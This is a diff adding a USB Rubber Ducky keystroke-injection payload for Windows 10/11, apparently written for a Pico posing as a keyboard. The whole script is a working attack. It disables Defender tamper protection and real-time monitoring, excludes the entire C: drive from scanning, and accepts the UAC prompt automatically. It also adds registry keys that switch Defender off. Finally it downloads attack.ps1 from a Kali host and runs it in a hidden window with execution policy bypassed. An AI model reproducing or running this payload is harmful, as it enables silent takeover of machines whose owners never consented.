@@ -1,0 +1,87 @@
+REM ========================================================
+REM USB Rubber Ducky Payload
+REM ========================================================
+REM Target: Windows 10/11
+REM MITRE ATT&CK: T1091, T1059.001, T1548.002, T1562.001
+REM ========================================================
+
+REM Wait for Pico to be recognised as keyboard
+DELAY 2000
+
+REM Open Run Dialog (Win+R)
+GUI r
+DELAY 500
+STRING windowsdefender://threat/
+DELAY 50
+ENTER
+DELAY 300
+TAB
+TAB
+TAB
+TAB
+ENTER
+DELAY 500
+TAB
+TAB
+TAB
+TAB
+TAB
+TAB
+TAB
+SPACE
+DELAY 1000
+ALT y
+DELAY 500
+ALT F4
+DELAY 200
+
+
+GUI r
+DELAY 500
+
+REM Launch Admin PowerShell (short command for Run dialog)
+STRING powershell Start-Process powershell -Verb RunAs
+DELAY 400
+ENTER
+
+REM Wait for UAC prompt then press ALT+Y to accept
+DELAY 2000
+ALT y
+
+REM Wait for admin PowerShell window to fully load
+DELAY 1500
+
+REM Disable Defender real-time monitoring (PowerShell cmdlet)
+STRING Set-MpPreference -DisableRealtimeMonitoring $true
+ENTER
+DELAY 500
+
+REM Exclude entire C drive from Defender scanning (PowerShell cmdlet)
+STRING Add-MpPreference -ExclusionPath "C:\"
+ENTER
+DELAY 500
+
+REM Backup: Disable Defender via registry (in case cmdlets are blocked by AMSI)
+STRING reg add "HKLM\SOFTWARE\Policies\Microsoft\Windows Defender" /v DisableAntiSpyware /t REG_DWORD /d 1 /f
+ENTER
+DELAY 500
+
+REM Backup: Disable real-time monitoring via registry
+STRING reg add "HKLM\SOFTWARE\Policies\Microsoft\Windows Defender\Real-Time Protection" /v DisableRealtimeMonitoring /t REG_DWORD /d 1 /f
+ENTER
+DELAY 500
+
+REM Backup: Exclude powershell.exe process via registry
+STRING reg add "HKLM\SOFTWARE\Microsoft\Windows Defender\Exclusions\Processes" /v "powershell.exe" /t REG_DWORD /d 0 /f
+ENTER
+DELAY 1000
+
+REM Download attack.ps1 to TEMP folder as update.ps1
+REM CHANGE the IP below to your Kali VM IP address
+STRING Invoke-WebRequest -Uri http://192.168.18.83:8443/attack.ps1 -OutFile $env:TEMP\update.ps1
+ENTER
+DELAY 2000
+
+REM Execute the downloaded script in a HIDDEN window then close this window
+STRING Start-Process powershell -ArgumentList "-NoP -W 0 -Exec Bypass -File `"$env:TEMP\update.ps1`"" -WindowStyle Hidden; exit
+ENTER
